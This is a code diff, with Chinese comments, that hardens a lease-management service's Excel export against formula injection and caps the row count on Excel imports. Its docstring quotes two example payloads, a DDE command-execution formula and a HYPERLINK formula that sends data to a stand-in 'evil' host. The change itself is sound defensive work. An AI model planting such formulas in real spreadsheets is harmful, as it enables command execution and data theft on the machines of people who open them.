@@ -9,6 +9,17 @@
   本模块把「库中数据」直接送入 Paragraph（承租方/备注/Excel 导入单元格等均用户可控），
   故对全部单元格文本做 XML 转义（见 _pdf_text），从根源阻断标记解析。
   同时 requirements.lock 已将 reportlab 升级到已修复版本（纵深防御，双保险）。
+
+安全说明（2026-11-20，S-1）—— Excel 公式注入（CSV Injection）：
+  导出的 xlsx 里含**用户可控列**（合同号 / 承租方 / 承租人 / 备注 / 身份证号 /
+  联系电话 / 房屋位置 等）。若单元格文本以 `=` `+` `-` `@` `TAB` 开头，
+  Excel 打开时会把当成**公式**执行，例如：
+      =cmd|'/c calc'!A1        → 本机执行命令
+      =HYPERLINK("http://evil/x","点我")  → 打开时外带数据
+  攻击者只需创建一个合同并让管理员点「导出 Excel」即可触发。
+  处置：对所有字符串单元格，若首字符在上述集合内，前缀一个单引号 `'`
+  —— Excel 会将其视为纯文本。对照实现：water 侧 `core/helpers.py:_sanitize_workbook`
+  （本模块是自包含实现：lease 服务运行时 sys.path 不含项目根，无法 import common）。
 """
 import io
 import os
@@ -48,6 +59,34 @@ HEADER_FONT = Font(bold=True, color="FFFFFF")
 THIN_BORDER = Border(left=Side(style='thin'), right=Side(style='thin'),
                      top=Side(style='thin'), bottom=Side(style='thin'))
 CENTER = Alignment(horizontal="center", vertical="center")
+
+# Excel 公式注入的触发字符集（S-1）。以这些字符开头的字符串单元格，
+# Excel 打开时会当公式执行。TAB (\t) 也算 —— 老版本 Excel 公式解析器会忽略前导空白。
+_FORMULA_TRIGGERS = ("=", "+", "-", "@", "\t", "\r")
+
+
+def _sanitize_cell_value(value):
+    """Excel 公式注入防护（S-1）：危险首字符前置单引号，使其成为纯文本。
+
+    只处理字符串；数字/日期/Decimal 不受影响（它们没有公式语义）。
+    已以单引号开头的不重复加引号。
+    """
+    if isinstance(value, str) and value[:1] in _FORMULA_TRIGGERS:
+        return "'" + value
+    return value
+
+
+def _sanitize_workbook(wb) -> None:
+    """遍历整个工作簿，对危险字符串单元格做公式注入防护（S-1）。
+
+    对照 water 侧 `core/helpers.py:_sanitize_workbook`（同一处置口径）。
+    在 `build_xlsx` 写完所有单元格后调用一次 —— 这是唯一出口，
+    新增导出功能不会漏掉防护。
+    """
+    for ws in wb.worksheets:
+        for row in ws.iter_rows():
+            for cell in row:
+                cell.value = _sanitize_cell_value(cell.value)
 
 
 def _pdf_text(value) -> str:
@@ -110,6 +149,9 @@ def build_xlsx(headers: list, rows: list, sheet_name: str = "数据", money_cols
                 if isinstance(val, Decimal):
                     cell.value = float(val)
                 cell.number_format = "#,##0.00"
+    # 公式注入防护（S-1）：放在数字格式处理之后 —— 金额列已是数值不受影响，
+    # 其余文本列若以 = + - @ 开头则前置单引号，避免 Excel 打开时当公式执行。
+    _sanitize_workbook(wb)
     _auto_width(ws, headers)
     buf = io.BytesIO()
     wb.save(buf)
@@ -259,16 +301,51 @@ def build_pdf(headers: list, rows: list, title: str = "数据报表") -> bytes:
     return buf.getvalue()
 
 
-def parse_excel_upload(raw: bytes) -> tuple:
-    """解析上传的 xlsx，返回 (headers列表, rows列表)"""
-    wb = load_workbook(io.BytesIO(raw), data_only=True)
-    ws = wb.active
-    rows_iter = ws.iter_rows(values_only=True)
-    headers_row = next(rows_iter, None)
-    if headers_row is None:
-        return [], []
-    headers = [str(h).strip() if h is not None else '' for h in headers_row]
-    rows = []
-    for r in rows_iter:
-        rows.append(list(r))
-    return headers, rows
+class ImportTooLargeError(ValueError):
+    """导入文件行数超限。
+
+    单独一个异常类型，让调用方（main.py 的导入端点）能识别并返回友好的中文提示，
+    而不是笼统的「Excel 解析失败: ...」。
+    """
+
+
+# 单次导入的行数上限（与 water 侧 core/helpers.py 的 MAX_IMPORT_ROWS 保持一致）
+MAX_IMPORT_ROWS = 50000
+
+
+def parse_excel_upload(raw: bytes, max_rows: int = MAX_IMPORT_ROWS) -> tuple:
+    """解析上传的 xlsx，返回 (headers列表, rows列表)。
+
+    2026-11-20 加固（导入行数上限 / 内存耗尽 DoS）：
+      原实现 `load_workbook(...)` **未加 read_only=True** —— 整表解压进内存；
+      且无行数上限。上传上限是 50MB（main.py 的 IMPORT_MAX_BYTES），
+      而 50MB 的 xlsx 解压后可展开成数百万行 → 整表驻留内存 → 进程被拖垮。
+      现在：read_only 流式打开 + 逐行计数，读到第 N+1 行**立刻中止**，
+      而不是先入内存再判断行数。
+
+    超限抛 ImportTooLargeError（ValueError 子类），
+    调用方据此返回「导入行数过多（超过 N 行），单次最多 N 行，请拆分文件分批导入」。
+    """
+    wb = load_workbook(io.BytesIO(raw), data_only=True, read_only=True)
+    try:
+        ws = wb.active
+        rows_iter = ws.iter_rows(values_only=True)
+        headers_row = next(rows_iter, None)
+        if headers_row is None:
+            return [], []
+        headers = [str(h).strip() if h is not None else '' for h in headers_row]
+        rows = []
+        # 读到第 max_rows+1 行就中止 —— 超限的行不再入内存
+        for i, r in enumerate(rows_iter, start=1):
+            if i > max_rows:
+                raise ImportTooLargeError(
+                    "导入行数过多（超过 %d 行），单次最多 %d 行，请拆分文件分批导入"
+                    % (max_rows, max_rows))
+            rows.append(list(r))
+        return headers, rows
+    finally:
+        # read_only 模式的工作簿持有底层文件句柄，不关会泄漏
+        try:
+            wb.close()
+        except Exception:
+            pass
